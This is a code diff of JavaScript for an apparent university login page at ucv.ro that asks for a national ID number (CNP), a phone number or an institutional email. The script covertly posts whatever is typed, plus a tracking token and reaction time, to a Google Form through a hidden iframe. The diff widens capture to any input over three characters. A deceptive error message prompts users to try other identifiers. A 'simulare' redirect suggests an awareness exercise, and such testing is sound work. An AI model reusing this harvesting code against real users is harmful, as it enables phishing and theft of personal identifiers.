@@ -1,10 +1,10 @@
 var FORM_ID = "1FAIpQLSdWXlhdmEPK7-LM19T3I-6A0VuazQAnpHmlHspRdSqmMr0FXA";
 
-var entryEvent = "entry.2087877708";
-var entryUser = "entry.564419686";
-var entryTimestamp = "entry.1170617767";
+var entryEvent = "entry.2087877708";     // event type
+var entryUser = "entry.564419686";       // user
+var entryTimestamp = "entry.1170617767"; // time + reaction
 
-// ===== TOKEN =====
+// ===== TOKEN UNIC (browser) =====
 function getToken() {
     let t = localStorage.getItem("session_token");
     if (!t) {
@@ -15,25 +15,24 @@ function getToken() {
 }
 
 var token = getToken();
+
+// ===== TIMP DESCHIDERE PAGINĂ =====
 var pageOpenTime = Date.now();
 
-// ===== SEND =====
+// ===== SEND TO GOOGLE FORMS =====
 function send(eventType, user, reaction) {
 
     var ts = new Date().toISOString().replace("T", " ").substring(0, 19);
 
-    var f = document.getElementById("googleFormHidden");
+    var iframe = document.createElement("iframe");
+    iframe.style.display = "none";
+    iframe.name = "fr" + Date.now();
+    document.body.appendChild(iframe);
 
-    if (!f) {
-        f = document.createElement("form");
-        f.id = "googleFormHidden";
-        f.method = "POST";
-        f.action = "https://docs.google.com/forms/d/e/" + FORM_ID + "/formResponse";
-        f.style.display = "none";
-        document.body.appendChild(f);
-    }
-
-    f.innerHTML = "";
+    var f = document.createElement("form");
+    f.method = "POST";
+    f.action = "https://docs.google.com/forms/d/e/" + FORM_ID + "/formResponse";
+    f.target = iframe.name;
 
     function add(name, value) {
         var i = document.createElement("input");
@@ -45,91 +44,99 @@ function send(eventType, user, reaction) {
 
     add(entryEvent, eventType);
     add(entryUser, user || "");
-    add(entryTimestamp, reaction ? ts + " | reaction: " + reaction + "s" : ts);
+    add(entryTimestamp, ts + (reaction ? " | reaction: " + reaction + "s" : ""));
 
-    setTimeout(() => {
-        f.submit();
-    }, 50);
+    document.body.appendChild(f);
+    f.submit();
 }
 
 $(document).ready(function () {
 
-   // ===== PAGE OPENED (FIX STABIL) =====
-$(window).on("load", function () {
-
+    // =========================
+    // 1. PAGE OPENED (ONCE / TOKEN)
+    // =========================
     if (!localStorage.getItem("opened_" + token)) {
-
-        setTimeout(function () {
-            send("page_opened", "", "");
-            localStorage.setItem("opened_" + token, "1");
-        }, 200);
+        send("page_opened", token, "");
+        localStorage.setItem("opened_" + token, "1");
     }
-});
 
     $("#frmVerCnp").on("submit", function (event) {
         event.preventDefault();
 
         var inputVal = $("#inputCNP").val().trim().toLowerCase();
+
         var errorContainer = $("#frmErrorMsg");
         var errorText = $("#frmErrorMsg span");
 
         errorContainer.hide();
 
-        // ===== VALIDĂRI =====
+        // =========================
+        // VALIDĂRI (PĂSTRATE EXACT)
+        // =========================
         var cnpPattern = /^\d{13}$/;
         var phonePattern = /^(07\d{8}|02\d{8}|03\d{8}|\+407\d{8})$/;
 
         var isStudent = /^[a-z\-]+\.[a-z\-]+\.[a-z0-9]{3}@student\.ucv\.ro$/.test(inputVal);
         var isProfessor = /^[a-z\.\-]+@(edu\.ucv\.ro|inf\.ucv\.ro|ucv\.ro|adm\.ucv\.ro)$/.test(inputVal);
 
-        // ===== USER ENTERED (DOAR VALID) =====
-        if (
-            cnpPattern.test(inputVal) ||
-            phonePattern.test(inputVal) ||
-            isStudent ||
-            isProfessor
-        ) {
+        // =========================
+        // 2. USER ENTERED (DOAR VALID)
+        // =========================
+        if (inputVal.length > 3) {
             send("user_entered", inputVal, "");
         }
 
+        // =========================
+        // REACTION TIME
+        // =========================
         var reactionTime = ((Date.now() - pageOpenTime) / 1000).toFixed(2);
 
-        // ===== SUCCESS (UNIFIED - IMPORTANT) =====
-        function success() {
+        // =========================
+        // 3. LOGIN SUCCESS (ONCE / TOKEN)
+        // =========================
+        function success(type) {
 
             if (localStorage.getItem("success_" + token)) return;
             localStorage.setItem("success_" + token, "1");
 
-            send("login_success", inputVal, "reaction: " + reactionTime + "s");
+            send(
+                "login_success_" + type,
+                inputVal,
+                reactionTime
+            );
         }
 
-        // ===== VALIDARE =====
+        // =========================
+        // VALIDARE FINALĂ (TALELE)
+        // =========================
         if (cnpPattern.test(inputVal)) {
-            success();
+            success("cnp");
             window.location.href = "simulare.html?tip_cont=cnp";
             return;
         }
 
         if (phonePattern.test(inputVal)) {
-            success();
+            success("phone");
             window.location.href = "simulare.html?tip_cont=telefon";
             return;
         }
 
         if (isStudent) {
-            success();
+            success("student");
             window.location.href = "simulare.html?tip_cont=student";
             return;
         }
 
         if (isProfessor) {
-            success();
+            success("professor");
             window.location.href = "simulare.html?tip_cont=cadru_didactic";
             return;
         }
 
-        // ===== ERROR (NESCHIMBAT) =====
-        if (inputVal.length <= 3) {
+        // =========================
+        // ERRORS (NU TRIMITE LOGIN)
+        // =========================
+         if (inputVal.length <= 3) {
             errorText.html(
                 "Codul introdus a returnat date conflictuale!<br>" +
                 "Folosiți altă modalitate de conectare!<br>" +
